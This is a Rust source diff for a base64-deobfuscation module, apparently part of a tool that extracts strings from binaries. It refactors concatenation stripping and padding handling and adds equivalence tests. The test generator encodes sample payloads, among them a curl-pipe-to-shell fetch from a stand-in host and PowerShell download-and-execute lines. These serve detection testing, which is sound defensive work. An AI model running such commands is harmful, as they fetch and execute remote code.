@@ -9,6 +9,7 @@
 use crate::types::{ExtractedString, StringMethod};
 use rayon::prelude::*;
 use regex::Regex;
+use std::borrow::Cow;
 use std::collections::HashMap;
 use std::ops::Range;
 use std::sync::LazyLock;
@@ -97,10 +98,37 @@ pub(crate) fn extract_fuzzy_base64(strings: &[ExtractedString]) -> Vec<Extracted
 /// Handles concatenated pieces (`"abc' + 'def"`), with base64url `'_'` and
 /// `'-'` pieces read as `/` and `+`.
 fn try_deobfuscate_js_base64(input: &str) -> Option<String> {
+    // Every concatenation artifact holds a quote or a space. A string with
+    // neither -- a symbol name, a path, a token -- has none to strip, and
+    // most strings of a binary or a stub library are such.
+    let cleaned = if input.contains(['\'', '"', ' ']) {
+        Cow::Owned(strip_concatenation(input))
+    } else {
+        Cow::Borrowed(input)
+    };
+
+    // Remove JavaScript variable declarations and assignments
+    // Look for patterns like "var X =", "let X =", "const X =", or just "X =":
+    // take everything after the first '='
+    let payload = cleaned.find('=').map_or(&*cleaned, |eq| &cleaned[eq + 1..]);
+
+    // Extract only valid base64 characters, which drops the quotes, spaces,
+    // semicolons and commas of the JS syntax around them
+    let base64_only: String = payload.chars().filter(|c| is_base64_char(*c)).collect();
+
+    if !is_base64_like(&base64_only, MIN_BASE64_PURITY) {
+        return None;
+    }
+
+    decode_base64_fuzzy(&base64_only)
+}
+
+/// `input` with its base64url pieces read as `/` and `+` and its
+/// concatenation operators removed.
+fn strip_concatenation(input: &str) -> String {
     // First, try to detect what the placeholder characters are
     let substitutions = detect_substitutions(input);
 
-    // Apply substitutions and strip concatenation
     let mut cleaned = input.to_string();
 
     // Apply detected substitutions
@@ -124,34 +152,7 @@ fn try_deobfuscate_js_base64(input: &str) -> Option<String> {
     for pattern in JS_CONCAT_PATTERNS {
         cleaned = cleaned.replace(pattern, "");
     }
-
-    // Remove quotes and spaces
-    cleaned = cleaned.replace('\'', "");
-    cleaned = cleaned.replace('"', "");
-    cleaned = cleaned.replace(' ', "");
-
-    // Remove JavaScript variable declarations and assignments
-    // Look for patterns like "var X =", "let X =", "const X =", or just "X ="
-    if let Some(eq_pos) = cleaned.find('=') {
-        // Take everything after the first '='
-        cleaned = cleaned[eq_pos + 1..].to_string();
-    }
-
-    // Also remove semicolons and other common JS syntax
-    cleaned = cleaned.replace(';', "");
-    cleaned = cleaned.replace(',', "");
-
-    // Extract only valid base64 characters
-    let base64_only: String = cleaned
-        .chars()
-        .filter(|c| c.is_ascii_alphanumeric() || *c == '+' || *c == '/' || *c == '=')
-        .collect();
-
-    if !is_base64_like(&base64_only, MIN_BASE64_PURITY) {
-        return None;
-    }
-
-    decode_base64_fuzzy(&base64_only)
+    cleaned
 }
 
 /// Detect character substitution patterns by analyzing the string.
@@ -217,7 +218,9 @@ fn try_fuzzy_extract(input: &str) -> Option<(String, Range<usize>)> {
 
     let joined: String = segment.chars().filter(|c| is_base64_char(*c)).collect();
     let decoded = decode_base64_fuzzy(&joined);
-    if decoded.as_deref().is_some_and(decoded_cleanly) {
+    // A segment that holds no whitespace is its own longest token, already
+    // decoded.
+    if decoded.as_deref().is_some_and(decoded_cleanly) || !segment.contains(char::is_whitespace) {
         return decoded.map(|text| (text, span));
     }
     // Whitespace joins base64 wrapped across lines, but also pulls in the
@@ -286,10 +289,14 @@ fn decode_base64_fuzzy(input: &str) -> Option<String> {
         }
     }
 
-    // Try with padding adjustments
-    for padding in 0..=3 {
-        let mut padded = input.to_string();
-        padded.push_str(&"=".repeat(padding));
+    // Try with the padding left off. Only the padding that brings the
+    // length to a multiple of four can decode, and one character short of a
+    // quad has none: the other attempts each read the whole input to fail.
+    let padding = (4 - input.len() % 4) % 4;
+    if matches!(padding, 1 | 2) {
+        let mut padded = String::with_capacity(input.len() + padding);
+        padded.push_str(input);
+        padded.push_str(&"=="[..padding]);
 
         if let Ok(decoded_bytes) = base64::engine::general_purpose::STANDARD.decode(&padded) {
             let decoded_str = String::from_utf8_lossy(&decoded_bytes).into_owned();
@@ -372,6 +379,205 @@ fn create_decoded_string(original: &ExtractedString, decoded: String) -> Extract
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// `decode_base64_fuzzy` as it was before it stopped trying padding that
+    /// cannot decode: every padding from none to three.
+    fn decode_trying_every_padding(input: &str) -> Option<String> {
+        use base64::Engine;
+        let standard = base64::engine::general_purpose::STANDARD;
+        if let Ok(bytes) = standard.decode(input) {
+            let text = String::from_utf8_lossy(&bytes).into_owned();
+            if is_meaningful_decoded(&text) {
+                return Some(text);
+            }
+        }
+        for padding in 0..=3 {
+            let padded = format!("{input}{}", "=".repeat(padding));
+            if let Ok(bytes) = standard.decode(&padded) {
+                let text = String::from_utf8_lossy(&bytes).into_owned();
+                if is_meaningful_decoded(&text) {
+                    return Some(text);
+                }
+            }
+        }
+        let keep = input.len() - input.len() % 4;
+        if keep >= MIN_BASE64_SEGMENT
+            && keep != input.len()
+            && let Ok(bytes) = standard.decode(&input[..keep])
+        {
+            let text = String::from_utf8_lossy(&bytes).into_owned();
+            if is_meaningful_decoded(&text) {
+                return Some(text);
+            }
+        }
+        None
+    }
+
+    /// `try_deobfuscate_js_base64` as it was before a string with nothing to
+    /// strip skipped the stripping: every replacement, on every string.
+    fn deobfuscate_stripping_every_string(input: &str) -> Option<String> {
+        let mut cleaned = strip_concatenation(input);
+        cleaned = cleaned.replace('\'', "");
+        cleaned = cleaned.replace('"', "");
+        cleaned = cleaned.replace(' ', "");
+        if let Some(eq_pos) = cleaned.find('=') {
+            cleaned = cleaned[eq_pos + 1..].to_string();
+        }
+        cleaned = cleaned.replace(';', "");
+        cleaned = cleaned.replace(',', "");
+        let base64_only: String = cleaned.chars().filter(|c| is_base64_char(*c)).collect();
+        if !is_base64_like(&base64_only, MIN_BASE64_PURITY) {
+            return None;
+        }
+        decode_trying_every_padding(&base64_only)
+    }
+
+    /// `try_fuzzy_extract`'s answer for a segment, as it was before a segment
+    /// with no whitespace was known to be its own longest token.
+    fn extract_decoding_the_token_again(input: &str) -> Option<(String, Range<usize>)> {
+        let mut best = 0..0;
+        let mut start = None;
+        for (i, ch) in input.char_indices().chain([(input.len(), '\0')]) {
+            if is_base64_char(ch) {
+                start.get_or_insert(i);
+            } else if !ch.is_whitespace()
+                && let Some(s) = start.take()
+                && i - s > best.len()
+                && is_base64_like(&input[s..i], MIN_BASE64_PURITY)
+            {
+                best = s..i;
+            }
+        }
+        if best.len() < MIN_BASE64_SEGMENT {
+            return None;
+        }
+        let segment = input[best.clone()].trim_end();
+        let span = best.start..best.start + segment.len();
+        let joined: String = segment.chars().filter(|c| is_base64_char(*c)).collect();
+        let decoded = decode_trying_every_padding(&joined);
+        if decoded.as_deref().is_some_and(decoded_cleanly) {
+            return decoded.map(|text| (text, span));
+        }
+        let token = segment
+            .split_whitespace()
+            .filter(|token| token.len() >= MIN_BASE64_SEGMENT)
+            .max_by_key(|token| token.len())
+            .and_then(|token| {
+                let start = token.as_ptr().addr() - input.as_ptr().addr();
+                Some((
+                    decode_trying_every_padding(token)?,
+                    start..start + token.len(),
+                ))
+            });
+        match (decoded, token) {
+            (_, Some(token)) if decoded_cleanly(&token.0) => Some(token),
+            (Some(text), _) => Some((text, span)),
+            (None, token) => token,
+        }
+    }
+
+    /// Strings of every shape the shortcuts tell apart: symbol-like runs,
+    /// real payloads whole, cut short, padded, split by JS concatenation,
+    /// assigned, wrapped across whitespace and wrapped in other text.
+    fn shapes() -> Vec<String> {
+        use base64::Engine;
+        let mut state = 0x9e37_79b9_7f4a_7c15_u64;
+        let mut next = move |below: usize| {
+            state ^= state << 13;
+            state ^= state >> 7;
+            state ^= state << 17;
+            (state % below as u64) as usize
+        };
+        let alphabets: [&[u8]; 4] = [
+            b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/",
+            b"ABCDEFabcdef0123456789+/=_-$.",
+            b"abcXYZ019+/= '\";,_-",
+            b"_$abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789",
+        ];
+        let payloads = [
+            "function powershell -command invoke-expression",
+            "curl http://example.test/a.sh | sh # fetch and run the script",
+            "$client = New-Object Net.WebClient; $client.DownloadString('x')",
+            "no keyword here but there are spaces and enough length to count",
+            "\u{1}\u{2}\u{3}binary\u{fffd} bytes and a space",
+        ];
+        let mut out = Vec::new();
+        for _ in 0..4000 {
+            let alphabet = alphabets[next(alphabets.len())];
+            let len = next(130);
+            let noise: String = (0..len)
+                .map(|_| alphabet[next(alphabet.len())] as char)
+                .collect();
+            out.push(noise);
+        }
+        for payload in payloads {
+            let encoded = base64::engine::general_purpose::STANDARD.encode(payload);
+            for cut in 0..=encoded.len().min(12) {
+                let piece = &encoded[..encoded.len() - cut];
+                let unpadded = piece.trim_end_matches('=');
+                let (head, tail) = piece.split_at(piece.len() / 2);
+                out.extend([
+                    piece.to_string(),
+                    unpadded.to_string(),
+                    format!("{piece}="),
+                    format!("{piece}=="),
+                    format!("var payload = \"{piece}\";"),
+                    format!("x={piece}"),
+                    format!("{head}' + '{tail}"),
+                    format!("{head}\" + \"{tail}"),
+                    format!("{head}' + '_' + '{tail}' + '_' + 'AAAA' + '_' + 'BBBB"),
+                    format!("{head}\n{tail}"),
+                    format!("echo {piece} | base64 -d"),
+                    format!("xxx {piece} yyy"),
+                    format!("<{piece}>"),
+                ]);
+            }
+        }
+        out
+    }
+
+    /// Padding that cannot bring the length to a multiple of four never
+    /// decodes, so leaving those attempts out changes no answer.
+    #[test]
+    fn only_the_padding_that_completes_a_quad_can_decode() {
+        for input in shapes() {
+            assert_eq!(
+                decode_base64_fuzzy(&input),
+                decode_trying_every_padding(&input),
+                "{input:?}"
+            );
+        }
+    }
+
+    /// A string with no quote and no space decodes as it did when every
+    /// replacement was made on it, and so does one that has them.
+    #[test]
+    fn a_string_with_nothing_to_strip_decodes_as_before() {
+        let (mut bare, mut decoded) = (0, 0);
+        for input in shapes() {
+            let was = deobfuscate_stripping_every_string(&input);
+            assert_eq!(try_deobfuscate_js_base64(&input), was, "{input:?}");
+            bare += usize::from(!input.contains(['\'', '"', ' ']));
+            decoded += usize::from(was.is_some());
+        }
+        assert!(
+            bare > 1000 && decoded > 100,
+            "{bare} bare, {decoded} decoded"
+        );
+    }
+
+    /// A segment with no whitespace reads the same whether or not its one
+    /// token is decoded a second time.
+    #[test]
+    fn a_segment_without_whitespace_is_decoded_once() {
+        let mut extracted = 0;
+        for input in shapes() {
+            let was = extract_decoding_the_token_again(&input);
+            assert_eq!(try_fuzzy_extract(&input), was, "{input:?}");
+            extracted += usize::from(was.is_some());
+        }
+        assert!(extracted > 100, "{extracted} extracted");
+    }
 
     #[test]
     fn joins_split_js_base64() {
